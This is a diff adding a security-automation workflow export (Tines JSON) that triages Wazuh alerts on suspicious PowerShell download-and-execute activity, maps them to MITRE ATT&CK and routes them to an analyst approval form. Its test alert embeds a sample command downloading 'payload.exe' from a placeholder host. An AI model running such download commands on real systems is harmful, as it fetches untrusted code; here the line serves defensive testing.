@@ -1,0 +1,737 @@
+{
+  "schema_version": 30,
+  "standard_lib_version": 92,
+  "action_runtime_version": 83,
+  "name": "Workflow 001 - Suspicious PowerShell Download Execute",
+  "description": "Automates triage of suspicious PowerShell download-and-execute activity using Wazuh telemetry, internal enrichment, MITRE ATT&CK mapping, and analyst approval logic.",
+  "guid": "f4b95627fc23e7283cc16eb9487cbf9b",
+  "slug": "workflow_001_suspicious_powershell_download_execute",
+  "agents": [
+    {
+      "type": "Agents::WebhookAgent",
+      "name": "Receive Wazuh PowerShell Alert",
+      "disabled": false,
+      "description": null,
+      "guid": "a4e6b9201b54cb79a1b20860c2139b54",
+      "origin_story_identifier": "cloud:1e422f4e96ccde43d1883f31f694d422:f4b95627fc23e7283cc16eb9487cbf9b",
+      "options": {
+        "path": "daf7f0fe59434ca78e767fa56c504440",
+        "secret": "REDACTED",
+        "verbs": "get,post"
+      },
+      "reporting": {
+        "time_saved_value": 0,
+        "time_saved_unit": "minutes"
+      },
+      "monitoring": {
+        "monitor_all_events": false,
+        "monitor_failures": false,
+        "monitor_no_events_emitted": null
+      },
+      "template": {
+        "created_from_template_guid": null,
+        "created_from_template_version": null,
+        "template_tags": []
+      },
+      "width": null
+    },
+    {
+      "type": "Agents::EventTransformationAgent",
+      "name": "Extract Wazuh Alert Body",
+      "disabled": false,
+      "description": null,
+      "guid": "a273e9e5f2934c16dade41ddb1d7a128",
+      "origin_story_identifier": "cloud:1e422f4e96ccde43d1883f31f694d422:f4b95627fc23e7283cc16eb9487cbf9b",
+      "options": {
+        "mode": "message_only",
+        "loop": false,
+        "payload": {
+          "alert": "=receive_wazuh_powershell_alert.body"
+        }
+      },
+      "reporting": {
+        "time_saved_value": 0,
+        "time_saved_unit": "minutes"
+      },
+      "monitoring": {
+        "monitor_all_events": false,
+        "monitor_failures": false,
+        "monitor_no_events_emitted": null
+      },
+      "template": {
+        "created_from_template_guid": null,
+        "created_from_template_version": null,
+        "template_tags": []
+      },
+      "width": null,
+      "schedule": null
+    },
+    {
+      "type": "Agents::HTTPRequestAgent",
+      "name": "Send Test Wazuh Alert",
+      "disabled": false,
+      "description": null,
+      "guid": "a5bcd732c1e2b7017b9d8d87d84d1404",
+      "origin_story_identifier": "cloud:1e422f4e96ccde43d1883f31f694d422:f4b95627fc23e7283cc16eb9487cbf9b",
+      "options": {
+        "url": "https://example.invalid/redacted-tines-webhook",
+        "content_type": "application_json",
+        "method": "post",
+        "payload": {
+          "timestamp": "2026-07-04T10:30:00Z",
+          "rule": {
+            "id": "92052",
+            "level": 12,
+            "description": "Suspicious PowerShell script block detected"
+          },
+          "agent": {
+            "id": "001",
+            "name": "DESKTOP-QKT6LKD",
+            "ip": "192.168.56.20"
+          },
+          "data": {
+            "command": "Invoke-WebRequest http://example.invalid/payload.exe",
+            "technique": "T1059.001"
+          }
+        }
+      },
+      "reporting": {
+        "time_saved_value": 0,
+        "time_saved_unit": "minutes"
+      },
+      "monitoring": {
+        "monitor_all_events": false,
+        "monitor_failures": false,
+        "monitor_no_events_emitted": null
+      },
+      "template": {
+        "created_from_template_guid": null,
+        "created_from_template_version": null,
+        "template_tags": []
+      },
+      "width": null,
+      "schedule": null
+    },
+    {
+      "type": "Agents::TriggerAgent",
+      "name": "Validate Suspicious PowerShell Alert",
+      "disabled": false,
+      "description": null,
+      "guid": "577907fa4b8187df60a8e1fe6ab15e0b",
+      "origin_story_identifier": "cloud:1e422f4e96ccde43d1883f31f694d422:f4b95627fc23e7283cc16eb9487cbf9b",
+      "options": {
+        "rules": [
+          {
+            "type": "field==value",
+            "value": "92052",
+            "path": "<< extract_wazuh_alert_body.alert.rule.id>>"
+          }
+        ]
+      },
+      "reporting": {
+        "time_saved_value": 0,
+        "time_saved_unit": "minutes"
+      },
+      "monitoring": {
+        "monitor_all_events": false,
+        "monitor_failures": false,
+        "monitor_no_events_emitted": null
+      },
+      "template": {
+        "created_from_template_guid": null,
+        "created_from_template_version": null,
+        "template_tags": []
+      },
+      "width": null
+    },
+    {
+      "type": "Agents::EventTransformationAgent",
+      "name": "Build Investigation Context",
+      "disabled": false,
+      "description": null,
+      "guid": "ed3cdab881488e49cf8213c874754f90",
+      "origin_story_identifier": "cloud:1e422f4e96ccde43d1883f31f694d422:f4b95627fc23e7283cc16eb9487cbf9b",
+      "options": {
+        "mode": "message_only",
+        "loop": false,
+        "payload": {
+          "timestamp": "=extract_wazuh_alert_body.alert.timestamp",
+          "rule_id": "=extract_wazuh_alert_body.alert.rule.id",
+          "rule_level": "=extract_wazuh_alert_body.alert.rule.level",
+          "rule_description": "=extract_wazuh_alert_body.alert.rule.description",
+          "agent_name": "=extract_wazuh_alert_body.alert.agent.name",
+          "agent_ip": "=extract_wazuh_alert_body.alert.agent.ip",
+          "command": "=extract_wazuh_alert_body.alert.data.command",
+          "technique": "=extract_wazuh_alert_body.alert.data.technique"
+        }
+      },
+      "reporting": {
+        "time_saved_value": 0,
+        "time_saved_unit": "minutes"
+      },
+      "monitoring": {
+        "monitor_all_events": false,
+        "monitor_failures": false,
+        "monitor_no_events_emitted": null
+      },
+      "template": {
+        "created_from_template_guid": null,
+        "created_from_template_version": null,
+        "template_tags": []
+      },
+      "width": null,
+      "schedule": null
+    },
+    {
+      "type": "Agents::TriggerAgent",
+      "name": "Check High-Severity Alert",
+      "disabled": false,
+      "description": null,
+      "guid": "a64d96a1eefe18aceb95637e1ee75230",
+      "origin_story_identifier": "cloud:1e422f4e96ccde43d1883f31f694d422:f4b95627fc23e7283cc16eb9487cbf9b",
+      "options": {
+        "rules": [
+          {
+            "type": "field==value",
+            "value": "12",
+            "path": "<<build_investigation_context.rule_level>>"
+          }
+        ]
+      },
+      "reporting": {
+        "time_saved_value": 0,
+        "time_saved_unit": "minutes"
+      },
+      "monitoring": {
+        "monitor_all_events": false,
+        "monitor_failures": false,
+        "monitor_no_events_emitted": null
+      },
+      "template": {
+        "created_from_template_guid": null,
+        "created_from_template_version": null,
+        "template_tags": []
+      },
+      "width": null
+    },
+    {
+      "type": "Agents::EventTransformationAgent",
+      "name": "Add MITRE ATT&CK Context",
+      "disabled": false,
+      "description": null,
+      "guid": "df62a2163c1a2cfe14d1e43da0879c26",
+      "origin_story_identifier": "cloud:1e422f4e96ccde43d1883f31f694d422:f4b95627fc23e7283cc16eb9487cbf9b",
+      "options": {
+        "mode": "message_only",
+        "loop": false,
+        "payload": {
+          "technique_id": "=build_investigation_context.technique",
+          "technique_name": "PowerShell",
+          "tactic_id": "TA0002",
+          "tactic_name": "Execution",
+          "parent_technique": "Command and Scripting Interpreter",
+          "mitre_reference": "https://attack.mitre.org/techniques/T1059/001/",
+          "platform": "Windows"
+        }
+      },
+      "reporting": {
+        "time_saved_value": 0,
+        "time_saved_unit": "minutes"
+      },
+      "monitoring": {
+        "monitor_all_events": false,
+        "monitor_failures": false,
+        "monitor_no_events_emitted": null
+      },
+      "template": {
+        "created_from_template_guid": null,
+        "created_from_template_version": null,
+        "template_tags": []
+      },
+      "width": null,
+      "schedule": null
+    },
+    {
+      "type": "Agents::EventTransformationAgent",
+      "name": "Build Analyst Review Summary",
+      "disabled": false,
+      "description": null,
+      "guid": "34bc8379e044beb546bbacd493416669",
+      "origin_story_identifier": "cloud:1e422f4e96ccde43d1883f31f694d422:f4b95627fc23e7283cc16eb9487cbf9b",
+      "options": {
+        "mode": "message_only",
+        "loop": false,
+        "payload": {
+          "title": "Suspicious PowerShell alert on the affected endpoint",
+          "timestamp": "=build_investigation_context.timestamp",
+          "severity": "=build_investigation_context.rule_level",
+          "rule_id": "=build_investigation_context.rule_id",
+          "rule_description": "=build_investigation_context.rule_description",
+          "agent_name": "=build_investigation_context.agent_name",
+          "agent_ip": "=build_investigation_context.agent_ip",
+          "command": "=build_investigation_context.command",
+          "technique_id": "=add_mitre_att_ck_context.technique_id",
+          "technique_name": "=add_mitre_att_ck_context.technique_name",
+          "tactic_name": "=add_mitre_att_ck_context.tactic_name",
+          "analyst_recommendation": "Review command intent, source host, user context, and related endpoint activity before deciding on escalation."
+        }
+      },
+      "reporting": {
+        "time_saved_value": 0,
+        "time_saved_unit": "minutes"
+      },
+      "monitoring": {
+        "monitor_all_events": false,
+        "monitor_failures": false,
+        "monitor_no_events_emitted": null
+      },
+      "template": {
+        "created_from_template_guid": null,
+        "created_from_template_version": null,
+        "template_tags": []
+      },
+      "width": null,
+      "schedule": null
+    },
+    {
+      "type": "Agents::TriggerAgent",
+      "name": "Require Analyst Approval",
+      "disabled": false,
+      "description": null,
+      "guid": "8b73ae03e5bd9662d78496f5685870d6",
+      "origin_story_identifier": "cloud:1e422f4e96ccde43d1883f31f694d422:f4b95627fc23e7283cc16eb9487cbf9b",
+      "options": {
+        "rules": [
+          {
+            "path": "=analyst_approval_form.body.analyst_decision",
+            "type": "in",
+            "value": "Approve"
+          }
+        ]
+      },
+      "reporting": {
+        "time_saved_value": 0,
+        "time_saved_unit": "minutes"
+      },
+      "monitoring": {
+        "monitor_all_events": false,
+        "monitor_failures": false,
+        "monitor_no_events_emitted": null
+      },
+      "template": {
+        "created_from_template_guid": null,
+        "created_from_template_version": null,
+        "template_tags": []
+      },
+      "width": null
+    },
+    {
+      "type": "Agents::EventTransformationAgent",
+      "name": "Record Analyst Decision",
+      "disabled": false,
+      "description": null,
+      "guid": "594bdf807a2eb2af73f47a927ab020ed",
+      "origin_story_identifier": "cloud:1e422f4e96ccde43d1883f31f694d422:f4b95627fc23e7283cc16eb9487cbf9b",
+      "options": {
+        "mode": "message_only",
+        "loop": false,
+        "payload": {
+          "decision": "=FIRST(analyst_approval_form.body.analyst_decision)",
+          "rationale": "=analyst_approval_form.body.analyst_rationale",
+          "analyst": "=analyst_approval_form.headers.email",
+          "decision_timestamp": "=analyst_approval_form.headers.date"
+        }
+      },
+      "reporting": {
+        "time_saved_value": 0,
+        "time_saved_unit": "minutes"
+      },
+      "monitoring": {
+        "monitor_all_events": false,
+        "monitor_failures": false,
+        "monitor_no_events_emitted": null
+      },
+      "template": {
+        "created_from_template_guid": null,
+        "created_from_template_version": null,
+        "template_tags": []
+      },
+      "width": null,
+      "schedule": null
+    },
+    {
+      "type": "Agents::EventTransformationAgent",
+      "name": "Prepare Investigation Record",
+      "disabled": false,
+      "description": null,
+      "guid": "e7543cba59175ef86be6d58faf6dcc3d",
+      "origin_story_identifier": "cloud:1e422f4e96ccde43d1883f31f694d422:f4b95627fc23e7283cc16eb9487cbf9b",
+      "options": {
+        "mode": "message_only",
+        "loop": false,
+        "payload": {
+          "case_title": "=build_analyst_review_summary.title",
+          "alert_timestamp": "=build_analyst_review_summary.timestamp",
+          "severity": "=build_analyst_review_summary.severity",
+          "rule_id": "=build_analyst_review_summary.rule_id",
+          "rule_description": "=build_analyst_review_summary.rule_description",
+          "endpoint_name": "=build_analyst_review_summary.agent_name",
+          "endpoint_ip": "=build_analyst_review_summary.agent_ip",
+          "observed_command": "=build_analyst_review_summary.command",
+          "mitre_techinque_id": "=build_analyst_review_summary.technique_id",
+          "mitre_technique_name": "=build_analyst_review_summary.technique_name",
+          "mitre_tactic": "=build_analyst_review_summary.tactic_name",
+          "analyst_recommendation": "=build_analyst_review_summary.analyst_recommendation",
+          "analyst_decision": "=record_analyst_decision.decision",
+          "analyst_rationale": "=record_analyst_decision.rationale",
+          "analyst": "=record_analyst_decision.analyst",
+          "decision_timestamp": "=record_analyst_decision.decision_timestamp",
+          "investigation_status": "Approved for investigation record",
+          "containment_status": "No automatic containment performed"
+        }
+      },
+      "reporting": {
+        "time_saved_value": 0,
+        "time_saved_unit": "minutes"
+      },
+      "monitoring": {
+        "monitor_all_events": false,
+        "monitor_failures": false,
+        "monitor_no_events_emitted": null
+      },
+      "template": {
+        "created_from_template_guid": null,
+        "created_from_template_version": null,
+        "template_tags": []
+      },
+      "width": null,
+      "schedule": null
+    },
+    {
+      "type": "Agents::FormAgent",
+      "name": "Analyst Approval Form",
+      "disabled": false,
+      "description": null,
+      "guid": "20f6c1b546b5b9593bf43c38e90644a1",
+      "origin_story_identifier": "cloud:1e422f4e96ccde43d1883f31f694d422:f4b95627fc23e7283cc16eb9487cbf9b",
+      "options": {
+        "fields": "",
+        "mode": "success_page",
+        "submissionMessage": "Thank you for your submission",
+        "visibility": "team",
+        "anonymize": false,
+        "auto_submit": false,
+        "page_logo": {
+          "contents": "iVBORw0KGgoAAAANSUhEUgAAAFQAAAAYCAYAAABk8drWAAAACXBIWXMAAAsTAAALEwEAmpwYAAAAAXNSR0IArs4c6QAAAARnQU1BAACxjwv8YQUAAARCSURBVHgB7VhLctpAEB1k7LVyA/kEgRMEn8BQ5e8qcALjE1icAPsEkJW/VeATwA1QTmDlBCE7l3/kPblbTIiMJcVOeaFXBRrN9Mz0vOnu6ZExBQoUKFCgwAdByX4ZDAbuw8PDwWw2a+LVk+rAcZxgZWWl02g0QpMSl5eXXRlnvLq62kLfqcmIi4uLZqlU+lwulztJ/aGvJ/p+39nZ6cu8R3j30c/f3t7umP8MRwtXV1df7+/vb6iMmZNJVJ6enppom5ydnbVNCpAIjENZF786Fn1kMgLE1PDocRz0HyTJQKe2zNOjMbBO3o1sZgS2Ybw29KqYd0ZEKMg8AGl980zAS3BhqV0Sv0Qmsho8/iCQi5T6XED/WtJmoj7W9/b2Vgk9gXUGWM+JtoF4H/VdFEdK/HvB4UIxuZ+2A2SPlykFayLhXkJ9z/wDsJlHaTZld3fXR4ho7O3tHWudRbyrxC+Ca+L4rxFuyXlJ7c7j4yOtKcuuuXd3d+0XJvMkZPwFWpm4cV64sLTBawuGB/UYus7Pz7vUB3NOYLGxV+EsuIHrT2ydITNCn5/sxyfaKdO0x02Qo8wNY7Yt52ChmeOKraAN2ZxlyBxLZb6xFCuvxWN4UE361PGYYn1egli0KSQJxIy42VIfso959rCehplFOYYUkY0MCJvn68C5CDUJLi2ho7msExVa3Pk0QL9veJxIuZ3W0pkZIMNYR3GodSBjA3VVlsUAPK1HprCOuqoQpmHGRV3FzNfcQvZQpSx06YjcFx3fMW8E7mBK0W6egwEk+ObZKkjqIO0hR1Ih/0vfYeGhpmAwgLpUX4OkMQv7+/shCNV0i+GtBrlYX5Kn2QLjNTeCMVvby6KkZ7IhsF/E6jyTDhqDfZMBJAHzUHHGP1cOuR8mJ05PTz0zPzs2MfZM20BgLAfCXGzmEAYTWbN4YRPy3JQxNusauo1V3hF3yopg4T1TbISSB3nSKLhZgL6HLDN8oLxp3ga8vPSTfnD3MTcTzw1ypeHASI6NX88+5Jy1tTWmF1luMRw8voHIKeeZbHBTHGCJgGseW4dU7pySrm3m6w62trZa9o/kQcdrkTNwaw9c8fZVhcV+oqtb5FY0DDgSTw7TKgKT7+gkhH0jyQK6Tt4kG+7eMtmMIAasLj6ELULqtsfw8oJ1jdA+YGjgLYvvPCcoR84Yc63+UWiIxucf78HiSsuUZFvLTpgF73rzSAI3FMS0MnQJtUCSmD/KdwvdGFfyygnb5NZIBGI8ShzTpwnzUcpaWU2oh1p8ytOVmDIsxIlImOkB0w/9AGFDFhaabJhCmcNlH0zgYoGxXHKxHW451LSF86vXQPdQ6sYqy7BmhYlofs7NPpImaZumR5y3jzVvsFLI0nW6ko9WRG6oaVg0v/nA0JCwjHhx1aktw3jGA+yF8dykr2ZisRVsZLg4XpIcSGWOG+b5ilagQIECBZLxG5sJ41WbSDouAAAAAElFTkSuQmCC\n",
+          "display_logo": false,
+          "name": "nites.jpeg",
+          "type": "image/jpeg"
+        },
+        "page_width": "auto",
+        "pages_action_color": "#777FFF",
+        "pages_appearance_mode": "light",
+        "pages_background_color": "#F9F9F9",
+        "auto_close_tab_on_submit": false,
+        "url_identifier": "caed45f6da82898bc7a1ca41b5919af5"
+      },
+      "reporting": {
+        "time_saved_value": 0,
+        "time_saved_unit": "minutes"
+      },
+      "monitoring": {
+        "monitor_all_events": false,
+        "monitor_failures": false,
+        "monitor_no_events_emitted": null
+      },
+      "template": {
+        "created_from_template_guid": null,
+        "created_from_template_version": null,
+        "template_tags": []
+      },
+      "width": null
+    },
+    {
+      "type": "Agents::EventTransformationAgent",
+      "name": "Generate Analyst Approval Link",
+      "disabled": false,
+      "description": null,
+      "guid": "36e82ef35e8b9afda89fa14093e5ead2",
+      "origin_story_identifier": "cloud:1e422f4e96ccde43d1883f31f694d422:f4b95627fc23e7283cc16eb9487cbf9b",
+      "options": {
+        "mode": "message_only",
+        "loop": false,
+        "payload": {
+          "approval_url": "=PAGE.analyst_approval_form"
+        }
+      },
+      "reporting": {
+        "time_saved_value": 0,
+        "time_saved_unit": "minutes"
+      },
+      "monitoring": {
+        "monitor_all_events": false,
+        "monitor_failures": false,
+        "monitor_no_events_emitted": null
+      },
+      "template": {
+        "created_from_template_guid": null,
+        "created_from_template_version": null,
+        "template_tags": []
+      },
+      "width": null,
+      "schedule": null
+    }
+  ],
+  "diagram_notes": [],
+  "links": [
+    {
+      "source": 0,
+      "receiver": 1
+    },
+    {
+      "source": 1,
+      "receiver": 3
+    },
+    {
+      "source": 3,
+      "receiver": 4
+    },
+    {
+      "source": 4,
+      "receiver": 5
+    },
+    {
+      "source": 5,
+      "receiver": 6
+    },
+    {
+      "source": 6,
+      "receiver": 7
+    },
+    {
+      "source": 7,
+      "receiver": 12
+    },
+    {
+      "source": 8,
+      "receiver": 9
+    },
+    {
+      "source": 9,
+      "receiver": 10
+    },
+    {
+      "source": 11,
+      "receiver": 8
+    },
+    {
+      "source": 12,
+      "receiver": 11
+    }
+  ],
+  "diagram_layout": "{\"20f6c1b546b5b9593bf43c38e90644a1\":[0,-255],\"34bc8379e044beb546bbacd493416669\":[0,-405],\"36e82ef35e8b9afda89fa14093e5ead2\":[-360,-330],\"577907fa4b8187df60a8e1fe6ab15e0b\":[-15,-675],\"594bdf807a2eb2af73f47a927ab020ed\":[15,75],\"8b73ae03e5bd9662d78496f5685870d6\":[-360,15],\"a273e9e5f2934c16dade41ddb1d7a128\":[-360,-735],\"a4e6b9201b54cb79a1b20860c2139b54\":[-15,-825],\"a5bcd732c1e2b7017b9d8d87d84d1404\":[-330,-825],\"a64d96a1eefe18aceb95637e1ee75230\":[-15,-540],\"df62a2163c1a2cfe14d1e43da0879c26\":[-360,-465],\"e7543cba59175ef86be6d58faf6dcc3d\":[15,195],\"ed3cdab881488e49cf8213c874754f90\":[-360,-600]}",
+  "story_library_metadata": {},
+  "monitor_failures": false,
+  "synchronous_webhooks_enabled": false,
+  "integrations": [],
+  "sections": [],
+  "parent_only_send_to_story": false,
+  "send_to_story_timeout_enabled": false,
+  "send_to_story_timeout_duration_seconds": null,
+  "keep_events_for": 86400,
+  "reporting_status": true,
+  "send_to_story_enabled": false,
+  "entry_agent_guid": null,
+  "exit_agent_guids": [],
+  "api_entry_action_guids": [],
+  "api_exit_action_guids": [],
+  "send_to_story_access": null,
+  "send_to_story_access_source": 0,
+  "send_to_story_skill_use_requires_confirmation": true,
+  "pages": [
+    {
+      "containers": [
+        {
+          "guid": "fad7d443ef2e0bdae16600b1bf8ab544",
+          "ranking": 0,
+          "category": 0,
+          "name": "Container",
+          "layout": "vertical",
+          "alignment": "no_alignment",
+          "loop": "",
+          "spacing": "no_spacing",
+          "user_driven_loop": false
+        },
+        {
+          "guid": "4e1c6df58415943fabfee3f456832dc7",
+          "ranking": 1,
+          "category": 0,
+          "name": "Container",
+          "layout": "vertical",
+          "alignment": "no_alignment",
+          "loop": "",
+          "spacing": "no_spacing",
+          "user_driven_loop": false
+        },
+        {
+          "guid": "06b1341b4abc59303fd61147434d3c9f",
+          "ranking": 2,
+          "category": 0,
+          "name": "Container",
+          "layout": "vertical",
+          "alignment": "no_alignment",
+          "loop": "",
+          "spacing": "no_spacing",
+          "user_driven_loop": false
+        },
+        {
+          "guid": "e73b5eb3e39370187b617efad5ad4424",
+          "ranking": 3,
+          "category": 0,
+          "name": "Container",
+          "layout": "vertical",
+          "alignment": "no_alignment",
+          "loop": "",
+          "spacing": "no_spacing",
+          "user_driven_loop": false
+        },
+        {
+          "guid": "a35315d7fc466008ff3ab623e2238d1a",
+          "ranking": 4,
+          "category": 0,
+          "name": "Container",
+          "layout": "vertical",
+          "alignment": "no_alignment",
+          "loop": "",
+          "spacing": "no_spacing",
+          "user_driven_loop": false
+        },
+        {
+          "guid": "1d1d9a3a5663665fe1c0d4aa80a3b0d2",
+          "ranking": 5,
+          "category": 0,
+          "name": "Container",
+          "layout": "vertical",
+          "alignment": "no_alignment",
+          "loop": "",
+          "spacing": "no_spacing",
+          "user_driven_loop": false
+        }
+      ],
+      "conditions": [],
+      "fields": [
+        {
+          "guid": "4ab23aa440bdaff397e2f2dfb20940a6",
+          "name": "Heading",
+          "description": "",
+          "type": "TITLE",
+          "ranking": 0,
+          "container_guid": "fad7d443ef2e0bdae16600b1bf8ab544",
+          "width": "AUTO",
+          "width_type": "FLEX_WIDTH",
+          "width_fixed_px": 0,
+          "content": "Suspicious PowerShell Alert – Analyst Review"
+        },
+        {
+          "guid": "37f66a418abd8d759aa02924937afaf9",
+          "name": "Rich text",
+          "description": "",
+          "type": "PARAGRAPH",
+          "ranking": 0,
+          "container_guid": "4e1c6df58415943fabfee3f456832dc7",
+          "width": "AUTO",
+          "width_type": "FLEX_WIDTH",
+          "width_fixed_px": 0,
+          "content": "Review the alert details below. Select a decision and provide a rationale before submitting.\r\n\r\n**Note:** This workflow records the analyst’s decision only. No automatic endpoint containment will occur."
+        },
+        {
+          "guid": "455f8d6b2b98e31701dcb71327963836",
+          "name": "Rich text",
+          "description": "",
+          "type": "PARAGRAPH",
+          "ranking": 0,
+          "container_guid": "06b1341b4abc59303fd61147434d3c9f",
+          "width": "AUTO",
+          "width_type": "FLEX_WIDTH",
+          "width_fixed_px": 0,
+          "content": "Alert timestamp: <<build_analyst_review_summary.timestamp>>\nSeverity: <<build_analyst_review_summary.severity>>\nRule ID: <<build_analyst_review_summary.rule_id>>\nRule description: <<build_analyst_review_summary.rule_description>>\nEndpoint name: <<build_analyst_review_summary.agent_name>>\nEndpoint IP: <<build_analyst_review_summary.agent_ip>>\nObserved command: <<build_analyst_review_summary.command>>\nMITRE technique ID: <<build_analyst_review_summary.technique_id>>\nMITRE technique: <<build_analyst_review_summary.technique_name>>\nMITRE tactic: <<build_analyst_review_summary.tactic_name>>\nAnalyst recommendation: <<build_analyst_review_summary.analyst_recommendation>>"
+        },
+        {
+          "guid": "b4ae1c7ed76924dcfdb8a43741ba0a3e",
+          "name": "analyst_decision",
+          "description": "Select one decision: Approve, Reject, or Escalate.",
+          "type": "OPTION",
+          "ranking": 0,
+          "container_guid": "e73b5eb3e39370187b617efad5ad4424",
+          "width": "AUTO",
+          "width_type": "FLEX_WIDTH",
+          "width_fixed_px": 0,
+          "required": true,
+          "default_value": null,
+          "options": [
+            "Approve",
+            "Reject",
+            "Escalate"
+          ],
+          "multi_select": false,
+          "style": "primary",
+          "is_searchable": false
+        },
+        {
+          "guid": "d37b4383cd6f5591af16c34d86841a23",
+          "name": "analyst_rationale",
+          "description": "Explain the reason for the selected decision and any recommended follow-up actions.",
+          "type": "LONG_TEXT",
+          "ranking": 0,
+          "container_guid": "a35315d7fc466008ff3ab623e2238d1a",
+          "width": "AUTO",
+          "width_type": "FLEX_WIDTH",
+          "width_fixed_px": 0,
+          "required": true,
+          "default_value": null,
+          "max_characters": null,
+          "validation_pattern": null,
+          "validation_error_message": null
+        },
+        {
+          "guid": "4514de03c7eee943334d818a375d0e67",
+          "name": "Button",
+          "description": "",
+          "type": "BUTTON",
+          "ranking": 0,
+          "container_guid": "1d1d9a3a5663665fe1c0d4aa80a3b0d2",
+          "width": "AUTO",
+          "width_type": "FLEX_WIDTH",
+          "width_fixed_px": 0,
+          "content": "Submit Analyst Decision",
+          "default_value": null,
+          "style": "primary"
+        }
+      ],
+      "visibility": "team",
+      "agent_guid": "20f6c1b546b5b9593bf43c38e90644a1",
+      "success_message": "Thank you for your submission",
+      "loading_message": "",
+      "logo_contents": "iVBORw0KGgoAAAANSUhEUgAAAFQAAAAYCAYAAABk8drWAAAACXBIWXMAAAsT\nAAALEwEAmpwYAAAAAXNSR0IArs4c6QAAAARnQU1BAACxjwv8YQUAAARCSURB\nVHgB7VhLctpAEB1k7LVyA/kEgRMEn8BQ5e8qcALjE1icAPsEkJW/VeATwA1Q\nTmDlBCE7l3/kPblbTIiMJcVOeaFXBRrN9Mz0vOnu6ZExBQoUKFCgwAdByX4Z\nDAbuw8PDwWw2a+LVk+rAcZxgZWWl02g0QpMSl5eXXRlnvLq62kLfqcmIi4uL\nZqlU+lwulztJ/aGvJ/p+39nZ6cu8R3j30c/f3t7umP8MRwtXV1df7+/vb6iM\nmZNJVJ6enppom5ydnbVNCpAIjENZF786Fn1kMgLE1PDocRz0HyTJQKe2zNOj\nMbBO3o1sZgS2Ybw29KqYd0ZEKMg8AGl980zAS3BhqV0Sv0Qmsho8/iCQi5T6\nXED/WtJmoj7W9/b2Vgk9gXUGWM+JtoF4H/VdFEdK/HvB4UIxuZ+2A2SPlykF\nayLhXkJ9z/wDsJlHaTZld3fXR4ho7O3tHWudRbyrxC+Ca+L4rxFuyXlJ7c7j\n4yOtKcuuuXd3d+0XJvMkZPwFWpm4cV64sLTBawuGB/UYus7Pz7vUB3NOYLGx\nV+EsuIHrT2ydITNCn5/sxyfaKdO0x02Qo8wNY7Yt52ChmeOKraAN2ZxlyBxL\nZb6xFCuvxWN4UE361PGYYn1egli0KSQJxIy42VIfso959rCehplFOYYUkY0M\nCJvn68C5CDUJLi2ho7msExVa3Pk0QL9veJxIuZ3W0pkZIMNYR3GodSBjA3VV\nlsUAPK1HprCOuqoQpmHGRV3FzNfcQvZQpSx06YjcFx3fMW8E7mBK0W6egwEk\n+ObZKkjqIO0hR1Ih/0vfYeGhpmAwgLpUX4OkMQv7+/shCNV0i+GtBrlYX5Kn\n2QLjNTeCMVvby6KkZ7IhsF/E6jyTDhqDfZMBJAHzUHHGP1cOuR8mJ05PTz0z\nPzs2MfZM20BgLAfCXGzmEAYTWbN4YRPy3JQxNusauo1V3hF3yopg4T1TbISS\nB3nSKLhZgL6HLDN8oLxp3ga8vPSTfnD3MTcTzw1ypeHASI6NX88+5Jy1tTWm\nF1luMRw8voHIKeeZbHBTHGCJgGseW4dU7pySrm3m6w62trZa9o/kQcdrkTNw\naw9c8fZVhcV+oqtb5FY0DDgSTw7TKgKT7+gkhH0jyQK6Tt4kG+7eMtmMIAas\nLj6ELULqtsfw8oJ1jdA+YGjgLYvvPCcoR84Yc63+UWiIxucf78HiSsuUZFvL\nTpgF73rzSAI3FMS0MnQJtUCSmD/KdwvdGFfyygnb5NZIBGI8ShzTpwnzUcpa\nWU2oh1p8ytOVmDIsxIlImOkB0w/9AGFDFhaabJhCmcNlH0zgYoGxXHKxHW45\n1LSF86vXQPdQ6sYqy7BmhYlofs7NPpImaZumR5y3jzVvsFLI0nW6ko9WRG6o\naVg0v/nA0JCwjHhx1aktw3jGA+yF8dykr2ZisRVsZLg4XpIcSGWOG+b5ilag\nQIECBZLxG5sJ41WbSDouAAAAAElFTkSuQmCC\n",
+      "logo_filename": "nites.jpeg",
+      "display_logo": false,
+      "icon": ":house_buildings:",
+      "sso_groups": null,
+      "display_mode": "bordered",
+      "app": null
+    }
+  ],
+  "tags": [],
+  "time_saved_unit": "minutes",
+  "time_saved_value": 0,
+  "origin_story_identifier": "cloud:1e422f4e96ccde43d1883f31f694d422:f4b95627fc23e7283cc16eb9487cbf9b",
+  "recipients": [],
+  "integration_product": null,
+  "integration_vendor": null,
+  "llm_product_instructions": "",
+  "start_reference": null,
+  "app_endpoints": [],
+  "send_to_stories": [],
+  "exported_at": "2026-07-05T16:36:51Z",
+  "icon": ":simple_weather_api:"
+}
